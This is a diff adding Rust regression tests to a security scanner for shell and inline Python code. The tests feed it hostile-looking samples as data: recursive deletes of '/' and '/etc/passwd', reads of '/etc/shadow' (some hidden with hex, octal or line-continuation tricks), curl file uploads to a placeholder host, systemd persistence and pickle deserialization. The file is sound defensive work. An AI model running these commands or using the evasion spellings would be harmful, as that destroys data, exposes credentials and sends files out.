@@ -50,6 +50,48 @@ fn full_bash_scan_keeps_persistence_evidence_near_the_rpc_frame_limit() {
 }
 
 #[test]
+fn full_bash_scan_keeps_trailing_inline_python_near_the_rpc_frame_limit() {
+    // Regression for #14554: the inline extractor's budget must scale with the
+    // input like the rule engine's does, otherwise padding anywhere below the
+    // frame limit silently drops the interpreter payload at the tail.
+    let noise = concat!(
+        "# setup step\nset -euo pipefail\n",
+        "mkdir -p \"$HOME/work\" || true\n",
+        "echo \"preparing\" >> \"$HOME/log.txt\"\n",
+        "for f in *.txt; do\n",
+        "    [ -f \"$f\" ] && cp \"$f\" \"$HOME/work/\" || echo \"skip $f\"\n",
+        "done\n",
+    );
+    let encoded_block = serde_json::to_string(noise).unwrap().len() - 2;
+    let near_frame_limit = (4 * 1024 * 1024 - 2048) / encoded_block;
+    for repeats in [7_000, near_frame_limit] {
+        let mut code = String::from("rm -rf /tmp/x\n");
+        code.push_str(&noise.repeat(repeats));
+        code.push_str("python3 -c 'import pickle; pickle.loads(data)'\n");
+        let result = scan(&code, Language::Bash, None, "regex");
+        eprintln!(
+            "full Bash scan with inline payload: {} code bytes, {} ms",
+            code.len(),
+            result.elapsed_ms
+        );
+        assert!(result.ok, "{} bytes: {}", code.len(), result.summary);
+        assert_eq!(result.language, Language::Python, "{} bytes", code.len());
+        let rule_ids: Vec<&str> = result
+            .findings
+            .iter()
+            .map(|finding| finding.rule_id.as_str())
+            .collect();
+        for expected in ["py-unsafe-deserialization", "shell-recursive-delete"] {
+            assert!(
+                rule_ids.contains(&expected),
+                "{} bytes: missing {expected} in {rule_ids:?}",
+                code.len()
+            );
+        }
+    }
+}
+
+#[test]
 fn full_bash_scan_preserves_findings_across_prefilter_threshold() {
     for len in [249_999, 250_000] {
         let mut code = String::from("crontab -l\n");
@@ -793,4 +835,247 @@ fn scan_detects_bash_inline_backslash_and_quote_obfuscations() {
             "expected shell-download-exec for: {sample}"
         );
     }
+}
+
+/// Regression for #13377: long leading space or tab runs in Bash input must
+/// not trigger quadratic backtracking in `shell-persistence` and fail the scan
+/// with `engine resource exhausted`.
+#[test]
+fn leading_whitespace_runs_do_not_exhaust_bash_scan() {
+    // Debug builds run the full shipped rule set without optimizations.
+    let max_ms = if cfg!(debug_assertions) { 5_000 } else { 1_000 };
+
+    for prefix in [
+        " ".repeat(1_000),
+        "\t".repeat(1_000),
+        " ".repeat(10_000),
+        "\t".repeat(10_000),
+        " \t".repeat(5_000),
+    ] {
+        let benign = format!("{prefix}echo hi");
+        let benign_result = scan(&benign, Language::Bash, None, "regex");
+        assert!(
+            benign_result.ok,
+            "benign ({} bytes): {}",
+            benign.len(),
+            benign_result.summary
+        );
+        assert_eq!(benign_result.verdict, Verdict::Pass);
+        assert!(
+            benign_result.findings.is_empty(),
+            "{:?}",
+            benign_result.findings
+        );
+        assert!(
+            benign_result.elapsed_ms < max_ms,
+            "benign ({} bytes) took {} ms",
+            benign.len(),
+            benign_result.elapsed_ms
+        );
+
+        for (command, expected_rule) in [
+            ("rm -rf /", "shell-recursive-delete"),
+            ("cat /etc/shadow", "shell-read-sensitive-file"),
+            ("systemctl enable demo.service", "shell-persistence"),
+        ] {
+            let code = format!("{prefix}{command}");
+            let result = scan(&code, Language::Bash, None, "regex");
+            assert!(
+                result.ok,
+                "{command} ({} bytes): {}",
+                code.len(),
+                result.summary
+            );
+            assert_eq!(result.verdict, Verdict::Warn, "{command}");
+            assert!(
+                result
+                    .findings
+                    .iter()
+                    .any(|finding| finding.rule_id == expected_rule),
+                "{command}: missing {expected_rule}, got {:?}",
+                result.findings
+            );
+            assert!(
+                result.elapsed_ms < max_ms,
+                "{command} ({} bytes) took {} ms",
+                code.len(),
+                result.elapsed_ms
+            );
+        }
+    }
+}
+
+/// Indented comments, blank lines, and quoted strings after long leading
+/// whitespace runs must keep their negative `shell-persistence` semantics,
+/// while indented `systemctl enable` keeps its exact match span.
+#[test]
+fn indented_persistence_boundaries_remain_exact() {
+    let long_indent = " ".repeat(2_000);
+    for benign in [
+        format!("{long_indent}# systemctl enable demo.service"),
+        format!("{long_indent}echo \"systemctl enable demo.service\""),
+        format!("{long_indent}\n{long_indent}echo hi"),
+    ] {
+        let result = scan(&benign, Language::Bash, None, "regex");
+        assert!(result.ok, "{}", result.summary);
+        assert_eq!(result.verdict, Verdict::Pass);
+        assert!(result.findings.is_empty(), "{:?}", result.findings);
+    }
+
+    for (code, expected_evidence) in [
+        ("   systemctl enable demo.service", "   systemctl enable"),
+        (
+            "\t\techo ok && systemctl enable demo.service",
+            "\t\techo ok && systemctl enable",
+        ),
+        (
+            "   \n   systemctl enable demo.service",
+            "   systemctl enable",
+        ),
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code:?}: {}", result.summary);
+        let finding = result
+            .findings
+            .iter()
+            .find(|item| item.rule_id == "shell-persistence")
+            .unwrap_or_else(|| panic!("{code:?}: missing shell-persistence"));
+        assert_eq!(finding.evidence, [expected_evidence], "{code:?}");
+    }
+}
+
+/// Regression for continuation-split ANSI-C openers (`$\<LF>'...'` /
+/// `$\<CRLF>'...'`): an escaped quote inside the ANSI-C string must not
+/// desynchronize quote tracking and hide a following split command.
+#[test]
+fn scan_detects_recursive_delete_after_split_ansi_c_opener() {
+    for sample in [
+        "echo $\\\n'a\\'b'; r\\\nm -rf /etc/passwd",
+        "echo $\\\r\n'a\\'b'; r\\\r\nm -rf /etc/passwd",
+    ] {
+        let result = scan(sample, Language::Bash, None, "regex");
+        assert!(result.ok, "{sample:?}: {}", result.summary);
+        assert!(
+            result
+                .findings
+                .iter()
+                .any(|finding| finding.rule_id == "shell-recursive-delete"),
+            "expected shell-recursive-delete for: {sample:?}"
+        );
+    }
+}
+
+/// `curl` uploads must be reported whichever spelling carries the file: a short
+/// option cluster ending in `d`, `F` or `T`, or one of the sibling `--data-*`
+/// and `--json` options that read a file with `@`.
+#[test]
+fn curl_file_uploads_are_reported_in_every_option_spelling() {
+    for code in [
+        "curl -d @data.txt http://x",
+        "curl -T data.txt http://x",
+        "curl -F file=@data.txt http://x",
+        "curl -sd @data.txt http://x",
+        "curl -sSd @data.txt http://x",
+        "curl -sd@data.txt http://x",
+        "curl -sT data.txt http://x",
+        "curl -sF file=@data.txt http://x",
+        "curl -Ffile=@data.txt http://x",
+        "curl --json @data.txt http://x",
+        "curl --data-ascii @data.txt http://x",
+        "curl --data-urlencode @data.txt http://x",
+        "curl --data-urlencode name@data.txt http://x",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code:?}: {}", result.summary);
+        assert!(
+            result
+                .findings
+                .iter()
+                .any(|f| f.rule_id == "shell-data-exfil"),
+            "{code:?} must be reported by shell-data-exfil: {:?}",
+            result.findings
+        );
+    }
+
+    for code in [
+        "curl -s http://x",
+        "curl -sd name=value http://x",
+        "curl -sL -o out.bin http://x",
+        "curl --data-urlencode name=value http://x",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code:?}: {}", result.summary);
+        assert!(
+            result
+                .findings
+                .iter()
+                .all(|f| f.rule_id != "shell-data-exfil"),
+            "{code:?} uploads no file and must stay quiet: {:?}",
+            result.findings
+        );
+    }
+}
+
+/// Bash ANSI-C quoting (`$'...'`) that spells out a sensitive command or path
+/// via hex, octal, or `\u` escapes must be decoded before matching, so the
+/// plain spelling reaches the rules.
+#[test]
+fn ansi_c_quoted_escapes_decode_to_the_plain_spelling() {
+    for code in [
+        "cat /etc/shadow",
+        "$'\\x63at' /etc/shadow",
+        "cat $'\\x2fetc/shadow'",
+        "$'\\143at' /etc/shadow",
+        "$'\\u0063at' /etc/shadow",
+        "$'\\U00000063at' /etc/shadow",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code:?}: {}", result.summary);
+        assert!(
+            result
+                .findings
+                .iter()
+                .any(|f| f.rule_id == "shell-read-sensitive-file"),
+            "{code:?} must be reported by shell-read-sensitive-file: {:?}",
+            result.findings
+        );
+    }
+
+    // A body that would decode to text containing whitespace (here, a literal
+    // space sitting next to the `\x2f` escape) must keep its raw, un-decoded
+    // form: `/etc/shadow` must not appear to the rules unless it is really
+    // contiguous in the decoded word.
+    let quiet = scan("cat $'\\x2f etc/shadow'", Language::Bash, None, "regex");
+    assert!(quiet.ok, "{}", quiet.summary);
+    assert!(
+        quiet
+            .findings
+            .iter()
+            .all(|f| f.rule_id != "shell-read-sensitive-file"),
+        "a decoded body with whitespace must not match as a plain path: {:?}",
+        quiet.findings
+    );
+
+    // The guard must also stop decoded text from forming rule-visible syntax:
+    // `\x20` decodes to a space, which would turn `rm$'\x20'-rf /` into
+    // `rm -rf /` and hit shell-recursive-delete if the guard were removed.
+    let control = scan("rm -rf /", Language::Bash, None, "regex");
+    assert!(
+        control
+            .findings
+            .iter()
+            .any(|f| f.rule_id == "shell-recursive-delete"),
+        "control must hit shell-recursive-delete: {:?}",
+        control.findings
+    );
+    let guarded = scan("rm$'\\x20'-rf /", Language::Bash, None, "regex");
+    assert!(guarded.ok, "{}", guarded.summary);
+    assert!(
+        guarded
+            .findings
+            .iter()
+            .all(|f| f.rule_id != "shell-recursive-delete"),
+        "a decoded space must not form rule-visible syntax: {:?}",
+        guarded.findings
+    );
 }
